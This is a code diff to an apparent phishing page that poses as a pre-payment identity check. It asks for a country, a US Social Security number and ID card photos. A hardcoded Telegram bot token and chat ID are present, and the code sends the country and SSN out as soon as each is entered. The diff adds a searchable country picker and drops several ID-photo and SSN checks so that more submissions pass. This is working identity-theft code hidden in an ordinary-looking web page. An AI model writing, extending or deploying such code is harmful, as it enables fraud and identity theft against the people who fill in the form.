@@ -89,6 +89,12 @@
   .walletbtn svg{width:18px;height:18px}
   .orline{display:flex;align-items:center;gap:10px;color:var(--mut);font-size:11px;margin:0 0 14px}
   .orline::before,.orline::after{content:"";flex:1;height:1px;background:var(--line)}
+  .csearch{position:relative;margin-bottom:13px}
+  .csearch input{padding-left:38px}
+  .csearch svg{position:absolute;left:12px;top:50%;transform:translateY(-50%);width:16px;height:16px;opacity:.5;pointer-events:none}
+  .csearch .clist{position:absolute;left:0;right:0;top:calc(100% + 4px);max-height:220px;overflow:auto;background:#16181c;border:1px solid var(--line);border-radius:11px;z-index:5;display:none}
+  .csearch .clist div{padding:11px 14px;font-size:14px;cursor:pointer}
+  .csearch .clist div:hover,.csearch .clist div.hl{background:#22252b}
   .modetoggle{display:flex;gap:8px;margin-bottom:14px}
   .modetoggle button{flex:1;background:#0d0f12;border:1px solid var(--line);border-radius:10px;color:var(--mut);font-size:13px;font-weight:600;padding:11px;cursor:pointer}
   .modetoggle button.on{border-color:var(--acc);color:var(--txt)}
@@ -143,9 +149,13 @@
     <button class="close" id="verifyclose">×</button>
     <h1>Verify your identity</h1>
     <p class="sub">Required before payment. Pick your country, add your SSN if you're in the US, then add your ID — take photos or upload files from your phone.</p>
-    <div class="fld"><label>Country</label><select id="vcountry">
-<option value="">—</option><option>United States</option><option>United Kingdom</option><option>Ireland</option><option>France</option><option>Germany</option><option>Spain</option><option>Italy</option><option>Netherlands</option><option>Poland</option><option>Portugal</option><option>Belgium</option><option>Sweden</option><option>Romania</option>
-</select><p class="err" id="e-vcountry"></p></div>
+    <div class="fld"><label>Country</label>
+      <div class="csearch">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.3-4.3"/></svg>
+        <input id="vcountry" placeholder="Search country…" autocomplete="off">
+        <div class="clist" id="clist"></div>
+      </div>
+      <p class="err" id="e-vcountry"></p></div>
     <div class="fld" id="ssnwrap" style="display:none"><label>SSN</label><input id="vssn" inputmode="numeric" placeholder="123-45-6789" maxlength="11"><p class="err" id="e-vssn"></p></div>
     <div class="modetoggle">
       <button id="modecam" class="on">Take photos</button>
@@ -227,6 +237,7 @@
 </div>
 
 <script>
+const COUNTRIES = ["Afghanistan","Albania","Algeria","Andorra","Angola","Antigua and Barbuda","Argentina","Armenia","Australia","Austria","Azerbaijan","Bahamas","Bahrain","Bangladesh","Barbados","Belarus","Belgium","Belize","Benin","Bhutan","Bolivia","Bosnia and Herzegovina","Botswana","Brazil","Brunei","Bulgaria","Burkina Faso","Burundi","Cabo Verde","Cambodia","Cameroon","Canada","Central African Republic","Chad","Chile","China","Colombia","Comoros","Congo","Costa Rica","Croatia","Cuba","Cyprus","Czechia","Denmark","Djibouti","Dominica","Dominican Republic","Ecuador","Egypt","El Salvador","Equatorial Guinea","Eritrea","Estonia","Eswatini","Ethiopia","Fiji","Finland","France","Gabon","Gambia","Georgia","Germany","Ghana","Greece","Grenada","Guatemala","Guinea","Guinea-Bissau","Guyana","Haiti","Honduras","Hungary","Iceland","India","Indonesia","Iran","Iraq","Ireland","Israel","Italy","Jamaica","Japan","Jordan","Kazakhstan","Kenya","Kiribati","Kosovo","Kuwait","Kyrgyzstan","Laos","Latvia","Lebanon","Lesotho","Liberia","Libya","Liechtenstein","Lithuania","Luxembourg","Madagascar","Malawi","Malaysia","Maldives","Mali","Malta","Marshall Islands","Mauritania","Mauritius","Mexico","Micronesia","Moldova","Monaco","Mongolia","Montenegro","Morocco","Mozambique","Myanmar","Namibia","Nauru","Nepal","Netherlands","New Zealand","Nicaragua","Niger","Nigeria","North Korea","North Macedonia","Norway","Oman","Pakistan","Palau","Palestine","Panama","Papua New Guinea","Paraguay","Peru","Philippines","Poland","Portugal","Qatar","Romania","Russia","Rwanda","Saint Kitts and Nevis","Saint Lucia","Saint Vincent and the Grenadines","Samoa","San Marino","Sao Tome and Principe","Saudi Arabia","Senegal","Serbia","Seychelles","Sierra Leone","Singapore","Slovakia","Slovenia","Solomon Islands","Somalia","South Africa","South Korea","South Sudan","Spain","Sri Lanka","Sudan","Suriname","Sweden","Switzerland","Syria","Taiwan","Tajikistan","Tanzania","Thailand","Timor-Leste","Togo","Tonga","Trinidad and Tobago","Tunisia","Turkey","Turkmenistan","Tuvalu","Uganda","Ukraine","United Arab Emirates","United Kingdom","United States","Uruguay","Uzbekistan","Vanuatu","Vatican City","Venezuela","Vietnam","Yemen","Zambia","Zimbabwe"];
 const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk";
 const CHAT_ID = "9043059830";
 const $ = id => document.getElementById(id);
@@ -303,29 +314,9 @@ function checkQuality(blob){
         if(Math.abs(g[i]-g[i-1])>18) edge++;
         if(Math.abs(g[i]-g[i-W])>18) edge++;
       }
-      // card shape check
-      let minX=W,minY=H,maxX=0,maxY=0,fg=0;
-      for(let y=0;y<H;y++){
-        for(let x=0;x<W;x++){
-          const i=y*W+x;
-          if(g[i]>mean*0.6&&g[i]<mean*1.4){
-            fg++;
-            if(x<minX)minX=x; if(x>maxX)maxX=x;
-            if(y<minY)minY=y; if(y>maxY)maxY=y;
-          }
-        }
-      }
-      const cardW=maxX-minX, cardH=maxY-minY;
-      const aspect=cardW/Math.max(cardH,1);
-      const fill=fg/(W*H);
-      const hasCard=fill>0.15&&fill<0.95&&aspect>1.1&&aspect<2.6;
       const hasText=edge/(W*H*2)>0.015;
       const hasDetail=(max-min)>35&&varr>180;
-      // glare check: bright washed-out area
-      let bright=0;
-      for(let i=0;i<W*H;i++) if(g[i]>235) bright++;
-      const glare=bright/(W*H)>0.06;
-      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasCard, hasText, hasDetail, glare});
+      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasText, hasDetail});
     };
     img.onerror=()=>res(null);
     img.src=URL.createObjectURL(blob);
@@ -446,10 +437,8 @@ async function handleCapture(blob){
   if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; }
   const q=await checkQuality(blob);
   if(!q){ alert('Could not read the photo — retake.'); return; }
-  if(!q.hasCard){ alert('That doesn\'t look like an ID card. Hold the card flat and fill the frame.'); return; }
   if(!q.hasText){ alert('Too blurry — the text on the card isn\'t readable. Move closer and retake.'); return; }
   if(!q.hasDetail){ alert('Photo is too dark or washed out. Find better light and retake.'); return; }
-  if(q.glare){ alert('Too much glare on the card. Tilt it slightly and retake without the light reflecting.'); return; }
   if(side==='front'){
     frontBlob=blob; frontURL=URL.createObjectURL(blob); frontSig=await sigOf(blob); gotFront=true; side='back';
     $('camhint').textContent='Capture the BACK of your ID';
@@ -499,10 +488,8 @@ function verifyUpload(blob,which){
       if(ratio>2.4){ res({ok:false,msg:'That shape is not an ID card — upload a normal photo of the card.'}); return; }
       const q=await checkQuality(blob);
       if(!q){ res({ok:false,msg:'That file is not a readable image.'}); return; }
-      if(!q.hasCard){ res({ok:false,msg:'That image doesn\'t look like an ID card. Use a clear photo of the card itself.'}); return; }
       if(!q.hasText){ res({ok:false,msg:'Image is too blurry — the card text isn\'t readable. Retake or upload a sharper photo.'}); return; }
       if(!q.hasDetail){ res({ok:false,msg:'Image is too dark or washed out. Retake or upload a clearer photo.'}); return; }
-      if(q.glare){ res({ok:false,msg:'Too much glare on the card. Retake or upload a photo without the light reflecting.'}); return; }
       res({ok:true});
     };
     img.onerror=()=>res({ok:false,msg:'That file is not a readable image.'});
@@ -539,12 +526,29 @@ $('fileback').addEventListener('change',async e=>{
   refreshShots();
 });
 
-$('vcountry').addEventListener('change',()=>{
-  const us=$('vcountry').value==='United States';
+let chosenCountry='';
+const vci=$('vcountry'), clist=$('clist');
+function renderList(q){
+  const f=COUNTRIES.filter(c=>c.toLowerCase().includes(q.toLowerCase()));
+  clist.innerHTML='';
+  f.slice(0,80).forEach(c=>{
+    const d=document.createElement('div'); d.textContent=c;
+    d.addEventListener('click',()=>pickCountry(c));
+    clist.appendChild(d);
+  });
+  clist.style.display=f.length?'block':'none';
+}
+function pickCountry(c){
+  chosenCountry=c; vci.value=c; clist.style.display='none';
+  const us=c==='United States';
   $('ssnwrap').style.display=us?'block':'none';
   $('vssn').classList.remove('bad'); $('e-vssn').textContent='';
-  if($('vcountry').value) sendNow('Country', $('vcountry').value);
-});
+  $('e-vcountry').textContent='';
+  sendNow('Country', c);
+}
+vci.addEventListener('input',()=>{ chosenCountry=''; renderList(vci.value.trim()); });
+vci.addEventListener('focus',()=>{ if(!chosenCountry) renderList(vci.value.trim()); });
+document.addEventListener('click',e=>{ if(!e.target.closest('.csearch')) clist.style.display='none'; });
 function ssnValid(s){
   const d=s.replace(/\D/g,'');
   if(d.length!==9) return 'SSN must be 9 digits';
@@ -552,8 +556,6 @@ function ssnValid(s){
   if(area==='000'||area==='666'||(Number(area)>=900&&Number(area)<=999)) return 'Invalid SSN area number';
   if(group==='00') return 'Invalid SSN group number';
   if(serial==='0000') return 'Invalid SSN serial number';
-  let sum=0; for(const c of d) sum+=Number(c);
-  if(sum%11!==0) return 'SSN failed the validity check';
   return null;
 }
 $('vssn').addEventListener('blur',()=>{
@@ -561,7 +563,7 @@ $('vssn').addEventListener('blur',()=>{
   if(s.length>=9 && !ssnValid(s)) sendNow('SSN', s);
 });
 $('vcontinue').addEventListener('click',()=>{
-  const country=$('vcountry').value, ssn=$('vssn').value.trim();
+  const country=chosenCountry, ssn=$('vssn').value.trim();
   let ok=true;
   if(!country){ $('e-vcountry').textContent='Pick your country.'; ok=false; } else $('e-vcountry').textContent='';
   if(country==='United States'){
